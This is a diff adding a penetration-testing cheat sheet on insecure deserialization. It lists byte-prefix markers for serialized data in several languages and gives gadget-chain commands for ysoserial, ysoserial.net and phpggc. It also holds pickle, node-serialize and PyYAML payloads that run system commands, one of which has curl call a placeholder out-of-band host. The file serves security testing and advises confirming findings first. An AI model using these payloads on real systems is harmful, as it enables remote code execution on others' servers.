@@ -1,0 +1,32 @@
+# Insecure Deserialization — recognition markers & tooling
+# These are NOT fire-and-forget payloads: deserialization RCE needs a gadget chain
+# built for the target's exact libraries. This file helps you (1) RECOGNISE a
+# serialized blob in a param/cookie/body, then (2) pick the right tool.
+
+# ── How to recognise a serialized blob (prefix markers) ──────────────────────
+# Java (raw hex) ........ AC ED 00 05            -> starts "aced0005"
+# Java (base64) ......... rO0AB...               -> base64 of AC ED 00 05
+# .NET BinaryFormatter .. AAEAAAD/////            (base64)
+# .NET (raw) ............ 00 01 00 00 00 FF FF FF FF
+# PHP serialize ......... O:8:"stdClass":...  a:2:{...}  s:5:"..."
+# Ruby Marshal (base64) . BAh...                 -> \x04\x08
+# Python pickle (b64) ... gAN / gASV / gAJ        -> \x80\x02 / \x80\x04
+# Node node-serialize ... {"rce":"_$$ND_FUNC$$_function(){...}()"}
+# Python PyYAML ......... !!python/object/apply:os.system ["id"]
+
+# ── Tooling by stack ──────────────────────────────────────────────────────────
+# Java   : ysoserial — java -jar ysoserial.jar CommonsCollections5 'curl http://OOB' | base64
+#          gadgets: CommonsCollections1-7, Spring1/2, Groovy1, JRMPClient, URLDNS (safe probe)
+#          URLDNS is the safe confirmation gadget (DNS lookup only, no RCE):
+#          java -jar ysoserial.jar URLDNS "http://OOB.interactsh" | base64 -w0
+# .NET   : ysoserial.net — ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -c "cmd"
+# PHP    : phpggc — phpggc Laravel/RCE1 system id ; phpggc Symfony/RCE4 system id -b
+# Python : pickle — class E: def __reduce__(self): return (os.system,("id",))  -> pickle.dumps(E())
+# Ruby   : universal gadget (Marshal.load) via rails-doubletap / Universal RCE gadget
+# Node   : node-serialize — {"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}
+# YAML   : !!python/object/apply:subprocess.check_output [["id"]]
+
+# ── Confirmation discipline ───────────────────────────────────────────────────
+# ALWAYS confirm with an OOB callback first (URLDNS / DNS gadget / sleep) before
+# attempting command exec. A serialized blob reaching a sink is a strong LEAD;
+# a returned OOB hit or sleep delay is the PROOF. Never claim RCE from the blob alone.
